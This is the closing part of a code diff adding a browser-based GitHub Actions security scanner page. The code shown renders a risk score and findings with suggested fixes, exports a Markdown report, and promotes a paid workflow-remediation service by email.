+  if (score === 0)      return { level: 'CLEAN',    cls: 'low',      desc: 'No significant vulnerabilities detected. Keep monitoring.' };
+  if (score <= 25)      return { level: 'LOW',       cls: 'low',      desc: 'Minor hardening opportunities. Low exploitation risk.' };
+  if (score <= 50)      return { level: 'MODERATE',  cls: 'moderate', desc: 'Notable security gaps. Prioritise fixes before next release.' };
+  if (score <= 74)      return { level: 'HIGH',       cls: 'high',     desc: 'Serious vulnerabilities. Active exploitation risk — fix urgently.' };
+  return                       { level: 'CRITICAL',   cls: 'critical', desc: 'Severe blast radius. Immediate remediation required — systems at risk.' };
+}
+
+// ═══════════════════════════════════════════════════════════
+//  RENDER
+// ═══════════════════════════════════════════════════════════
+let currentFindings = [];
+let currentScore    = 0;
+
+function runScan(yaml) {
+  if (!yaml.trim()) {
+    currentFindings = [];
+    currentScore    = 0;
+    renderEmpty();
+    return;
+  }
+  const lines    = getLines(yaml);
+  const findings = [
+    ...checkUnpinnedActions(lines),
+    ...checkPRTargetCheckout(lines, yaml),
+    ...checkPermissions(lines, yaml),
+    ...checkStaticAWSCreds(lines),
+    ...checkScriptInjection(lines),
+    ...checkPersistCredentials(lines),
+  ];
+  currentFindings = findings;
+  currentScore    = computeScore(findings);
+  renderResults(findings, currentScore);
+}
+
+function renderEmpty() {
+  document.getElementById('score-section').style.display = 'none';
+  document.getElementById('cta-card').style.display = 'none';
+  document.getElementById('findings-container').innerHTML = `
+    <div class="empty-state">
+      <div class="empty-icon">🔍</div>
+      <div>Paste a GitHub Actions YAML above to begin scanning</div>
+    </div>`;
+}
+
+function renderResults(findings, score) {
+  // Show score gauge
+  document.getElementById('score-section').style.display = 'block';
+  const info = scoreToLevel(score);
+  const circumference = 2 * Math.PI * 46; // ≈ 289
+  const offset = circumference - (score / 100) * circumference;
+
+  const gaugeFg  = document.getElementById('gauge-fg');
+  const gaugeScoreEl = document.getElementById('gauge-score');
+  const scoreLevelEl = document.getElementById('score-level');
+  const scoreDescEl  = document.getElementById('score-desc');
+  const scoreBarFill = document.getElementById('score-bar-fill');
+
+  gaugeFg.style.strokeDashoffset = offset;
+  gaugeFg.style.stroke = getComputedStyle(document.documentElement)
+    .getPropertyValue(`--${info.cls === 'low' ? 'emerald' : info.cls === 'moderate' ? 'cyan' : info.cls === 'high' ? 'amber' : 'red'}-${info.cls === 'critical' ? '500' : '400'}`).trim()
+    || (info.cls === 'critical' ? '#ef4444' : info.cls === 'high' ? '#fbbf24' : info.cls === 'moderate' ? '#22d3ee' : '#34d399');
+
+  gaugeScoreEl.textContent  = score;
+  gaugeScoreEl.className    = `gauge-score c-${info.cls}`;
+  scoreLevelEl.textContent  = info.level;
+  scoreLevelEl.className    = `score-level c-${info.cls}`;
+  scoreDescEl.textContent   = info.desc;
+  scoreBarFill.style.width  = score + '%';
+  scoreBarFill.className    = `score-bar-fill bg-${info.cls}`;
+
+  // Show CTA
+  document.getElementById('cta-card').style.display = findings.length > 0 ? 'block' : 'none';
+
+  // Render findings
+  const container = document.getElementById('findings-container');
+  if (findings.length === 0) {
+    container.innerHTML = `<div class="clean-state">✅ No vulnerabilities detected — your workflow passes all 6 checks!</div>`;
+    return;
+  }
+
+  let html = `<h2>${findings.length} Finding${findings.length > 1 ? 's' : ''} Detected</h2>`;
+  findings.forEach((f, idx) => {
+    const sevCls = f.severity.toLowerCase();
+    const lineLabel = f.lineNo ? `Line ${f.lineNo}` : 'Workflow-level';
+    html += `
+    <div class="finding-card border-${sevCls}">
+      <div class="finding-header">
+        <span class="sev-pill sev-${sevCls}">${f.severity}</span>
+        <div>
+          <div class="finding-title">Check ${f.checkId}: ${escapeHtml(f.title)}</div>
+          <div class="finding-line">📍 ${lineLabel}</div>
+        </div>
+      </div>
+      <div class="finding-body">
+        <div class="finding-explain">${escapeHtml(f.explain)}</div>
+        ${f.lineNo ? `<div class="finding-snippet">${escapeHtml(f.snippet)}</div>` : ''}
+        <div class="fix-block">
+          <div class="fix-label">🔧 HARDENED FIX</div>
+          <pre class="fix-code">${escapeHtml(f.fix)}</pre>
+          <button class="copy-fix-btn" onclick="copyFix(${idx})">Copy</button>
+        </div>
+      </div>
+    </div>`;
+  });
+  container.innerHTML = html;
+}
+
+// ═══════════════════════════════════════════════════════════
+//  UTILITY
+// ═══════════════════════════════════════════════════════════
+function escapeHtml(str) {
+  return String(str)
+    .replace(/&/g, '&amp;')
+    .replace(/</g, '&lt;')
+    .replace(/>/g, '&gt;')
+    .replace(/"/g, '&quot;')
+    .replace(/'/g, '&#39;');
+}
+
+function showToast(msg) {
+  const t = document.getElementById('toast');
+  t.textContent = msg || '✓ Copied!';
+  t.classList.add('show');
+  setTimeout(() => t.classList.remove('show'), 2200);
+}
+
+function copyFix(idx) {
+  const f = currentFindings[idx];
+  if (!f) return;
+  navigator.clipboard.writeText(f.fix).then(() => showToast('✓ Hardened fix copied!')).catch(() => fallbackCopy(f.fix));
+}
+
+function fallbackCopy(text) {
+  const ta = document.createElement('textarea');
+  ta.value = text; ta.style.position = 'fixed'; ta.style.opacity = '0';
+  document.body.appendChild(ta); ta.select();
+  document.execCommand('copy'); document.body.removeChild(ta);
+  showToast('✓ Copied!');
+}
+
+// ═══════════════════════════════════════════════════════════
+//  CONTROLS
+// ═══════════════════════════════════════════════════════════
+function loadVulnerableSample() {
+  const ta = document.getElementById('yaml-input');
+  ta.value = VULNERABLE_SAMPLE;
+  runScan(VULNERABLE_SAMPLE);
+}
+
+function clearInput() {
+  document.getElementById('yaml-input').value = '';
+  renderEmpty();
+}
+
+// Live scan on input (debounced 350ms)
+let debounceTimer;
+document.getElementById('yaml-input').addEventListener('input', function() {
+  clearTimeout(debounceTimer);
+  debounceTimer = setTimeout(() => runScan(this.value), 350);
+});
+
+// ═══════════════════════════════════════════════════════════
+//  INTAKE MODAL
+// ═══════════════════════════════════════════════════════════
+function buildSummaryText() {
+  const level = scoreToLevel(currentScore);
+  let txt = `=== Brahmāstra GitHub Actions Blast-Radius Report ===\n`;
+  txt += `Score: ${currentScore}/100 — ${level.level}\n\n`;
+  if (currentFindings.length === 0) {
+    txt += 'No vulnerabilities detected.\n';
+  } else {
+    currentFindings.forEach((f, i) => {
+      txt += `[${f.severity}] Check ${f.checkId}: ${f.title}\n`;
+      if (f.lineNo) txt += `  Line ${f.lineNo}: ${f.snippet}\n`;
+      txt += `  → ${f.explain.substring(0, 120)}…\n\n`;
+    });
+  }
+  txt += `\nGenerated by Brahmāstra Security Scanner (100% client-side)\n`;
+  txt += `Scanner URL: ${window.location.href}`;
+  return txt;
+}
+
+function openIntakeModal() {
+  document.getElementById('modal-summary').textContent = buildSummaryText();
+  document.getElementById('modal-backdrop').classList.add('open');
+}
+
+function closeModal() {
+  document.getElementById('modal-backdrop').classList.remove('open');
+}
+
+function handleBackdropClick(e) {
+  if (e.target === document.getElementById('modal-backdrop')) closeModal();
+}
+
+function sendMailto() {
+  const name    = document.getElementById('modal-name').value.trim();
+  const email   = document.getElementById('modal-email').value.trim();
+  const repo    = document.getElementById('modal-repo').value.trim();
+  const context = document.getElementById('modal-context').value.trim();
+  const summary = buildSummaryText();
+
+  const subject = encodeURIComponent(`[Brahmāstra] 48-Hour PR Fix Request — Blast-Radius ${currentScore}/100 (${scoreToLevel(currentScore).level})`);
+  const body = encodeURIComponent(
+    `Hi,\n\nI'd like to request the 48-Hour Pay-On-Green Fix for my GitHub Actions workflow.\n\n` +
+    `Name: ${name || 'N/A'}\nEmail: ${email || 'N/A'}\nRepo: ${repo || 'N/A'}\n\n` +
+    `Additional Context:\n${context || 'N/A'}\n\n---\n${summary}`
+  );
+  window.open(`mailto:security@brahmastra.dev?subject=${subject}&body=${body}`, '_blank');
+}
+
+function copySummaryToClipboard() {
+  const txt = buildSummaryText();
+  navigator.clipboard.writeText(txt).then(() => showToast('✓ Summary copied!')).catch(() => fallbackCopy(txt));
+}
+
+// ═══════════════════════════════════════════════════════════
+//  DOWNLOAD HARDENED SUMMARY (.md)
+// ═══════════════════════════════════════════════════════════
+function downloadSummary() {
+  const level = scoreToLevel(currentScore);
+  let md = `# 🛡 Brahmāstra GitHub Actions Blast-Radius Report\n\n`;
+  md += `> Generated: ${new Date().toISOString()}  \n`;
+  md += `> Scanner: 100% client-side — YAML never transmitted\n\n`;
+  md += `## Blast-Radius Score\n\n`;
+  md += `**${currentScore} / 100 — ${level.level}**\n\n`;
+  md += `${level.desc}\n\n`;
+
+  if (currentFindings.length === 0) {
+    md += `## ✅ All 6 Checks Passed\n\nNo vulnerabilities detected.\n`;
+  } else {
+    md += `## Findings (${currentFindings.length})\n\n`;
+    currentFindings.forEach((f, i) => {
+      md += `### [${f.severity}] Check ${f.checkId}: ${f.title}\n\n`;
+      if (f.lineNo) md += `**Line:** ${f.lineNo}  \n**Snippet:** \`${f.snippet}\`\n\n`;
+      md += `**Exploit Explanation:**  \n${f.explain}\n\n`;
+      md += `**Hardened Fix:**\n\`\`\`yaml\n${f.fix}\n\`\`\`\n\n`;
+      md += `---\n\n`;
+    });
+  }
+
+  md += `## Remediation Service\n\n`;
+  md += `**Book $500 48-Hour Pay-On-Green Fix (Zero Prod AWS Access)**  \n`;
+  md += `Delivered via clean feature-branch PR in 48 hours. Zero production AWS Console admin credentials required—you owe $0 unless Checkov, Trivy & staging OIDC verification pass.\n\n`;
+  md += `→ [Request Fix](mailto:security@brahmastra.dev)\n\n`;
+  md += `---\n*Brahmāstra Security Scanner — 2026 TanStack / GhostAction Checklist (6 checks)*\n`;
+
+  const blob = new Blob([md], { type: 'text/markdown' });
+  const url  = URL.createObjectURL(blob);
+  const a    = document.createElement('a');
+  a.href = url; a.download = `brahmastra-blast-radius-${Date.now()}.md`;
+  document.body.appendChild(a); a.click();
+  document.body.removeChild(a); URL.revokeObjectURL(url);
+  showToast('⬇ Downloading summary…');
+}
+
+// ── Init ───────────────────────────────────────────────────
+document.addEventListener('keydown', e => { if (e.key === 'Escape') closeModal(); });
+</script>
+</body>
+</html>
